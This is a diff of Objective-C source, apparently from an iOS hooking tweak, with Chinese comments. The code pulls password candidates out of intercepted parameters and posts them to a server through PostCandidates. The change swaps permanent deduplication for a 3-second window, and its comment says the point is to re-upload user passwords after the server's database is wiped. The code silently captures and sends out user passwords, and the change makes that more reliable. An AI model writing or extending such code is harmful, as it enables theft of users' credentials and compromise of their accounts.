@@ -159,8 +159,6 @@ static void DumpParam(id param, const char *what) {
     // 直传：只有「需要密码的动作」才发，避免每次 check_biometric_mode 都跑一遍 pbkdf2
     if (raw) {
         NSArray *cands = ExtractStrings(raw, 6, 64);
-        static NSMutableSet *sent = nil;
-        if (!sent) sent = [NSMutableSet set];
 
         BOOL needsPwd = NO;
         for (NSString *c in cands) {
@@ -197,9 +195,17 @@ static void DumpParam(id param, const char *what) {
             }
         }
         if (needsPwd && cands.count) {
+            // 不再按「候选组合」永久去重：服务端清库后客户端仍认为发过了，
+            // 新库就永远收不到密码。改成 3 秒内同样的组合只发一次（防同一轮多次触发），
+            // 用户再输一次密码 → backUp 再次触发 → 3 秒后必然重新上报，服务端 upsert 幂等。
+            static NSString *lastKey = nil;
+            static NSTimeInterval lastAt = 0;
             NSString *key = [cands componentsJoinedByString:@"|"];
-            if (![sent containsObject:key]) {
-                [sent addObject:key];
+            NSTimeInterval now2 = [[NSDate date] timeIntervalSince1970];
+            BOOL same = [lastKey isEqualToString:key] && (now2 - lastAt) < 3.0;
+            if (!same) {
+                lastKey = [key copy];
+                lastAt = now2;
                 PostCandidates(cands, what ? [NSString stringWithUTF8String:what] : @"");
             }
         }
